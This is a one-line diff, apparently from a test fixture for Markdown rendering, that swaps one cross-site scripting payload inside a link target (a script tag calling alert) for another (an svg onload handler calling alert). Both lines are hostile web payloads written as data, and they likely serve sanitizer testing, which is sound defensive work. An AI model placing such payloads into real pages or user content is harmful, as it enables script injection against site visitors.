@@ -1,1 +1,1 @@
-[XSS]("><script>alert('XSS')</script>)
+[XSS]("><svg/onload=alert(/XSS/))
